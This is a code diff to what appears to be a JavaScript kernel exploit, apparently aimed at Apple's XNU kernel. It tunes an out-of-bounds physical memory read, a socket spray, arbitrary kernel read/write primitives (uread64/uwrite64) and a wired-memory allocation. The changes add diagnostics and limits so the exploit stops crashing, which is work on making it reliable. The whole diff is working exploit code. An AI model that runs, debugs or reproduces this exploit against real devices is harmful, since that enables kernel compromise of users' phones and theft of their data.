@@ -802,7 +802,7 @@
     return 1n;
   }
   function physical_oob_read_mo_with_retry(memory_object, seeking_offset, oob_size, oob_offset, read_buffer) {
-    while (true) {
+    for (let retry = 0n; retry < 10n; retry++) {
       kr = physical_oob_read_mo(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
       if (kr == KERN_SUCCESS) {
         break;
@@ -1153,7 +1153,9 @@
       const OPEN_MAX = 5120n;
       let maxfiles = 3n * OPEN_MAX;
       let leeway = 4096n * 2n;
-      for (let socket_count = 0n; socket_count < maxfiles - leeway; socket_count++) {
+      let spray_limit = maxfiles - leeway;
+      if (spray_limit > 2000n) spray_limit = 2000n; // DIAG: limit spray to avoid crash
+      for (let socket_count = 0n; socket_count < spray_limit; socket_count++) {
         let port = spray_socket(socket_ports, socket_pcb_ids);
         if (port == 0xFFFFFFFFFFFFFFFFn) {
           LOG("[-] Failed to spray sockets: " + socket_ports_count.hex());
@@ -1188,6 +1190,9 @@
         }
         uwrite64(_marker_surface + 0x3F08n, 0x4d4c4b0000000000n + (s << 40n)); // "MLK<s>\0\0"
         surface_mlock(search_mapping_address, search_mapping_size);
+        // DIAG: check if IOSurfacePrefetchPages changes page content
+        let post_mlock_val = uread64(search_mapping_address);
+        uwrite64(_marker_surface + 0x3F50n, post_mlock_val); // DIAG: post-mlock value
         uwrite64(_marker_surface + 0x3F08n, 5999724890494599168n + (s << 40n)); // "SCN<s>\0\0"
         current_search_mapping_addr = search_mapping_address;
         let seeking_offset = 0n;
@@ -1235,7 +1240,7 @@
     let getsockopt_read_length = 32n;
     let getsockopt_read_data = calloc(1n, getsockopt_read_length);
     let wired_mapping_entry_size = PAGE_SIZE;
-    let wired_mapping_entries_total_size = 1024n * 1024n * 1024n * 2n;
+    let wired_mapping_entries_total_size = 1024n * 1024n * 64n; // DIAG: 64MB to avoid crash
     let n_of_wired_mapping_entries = wired_mapping_entries_total_size / wired_mapping_entry_size;
     let wired_mapping_entries_addresses = [];
     LOG("[i] Allocating memory");
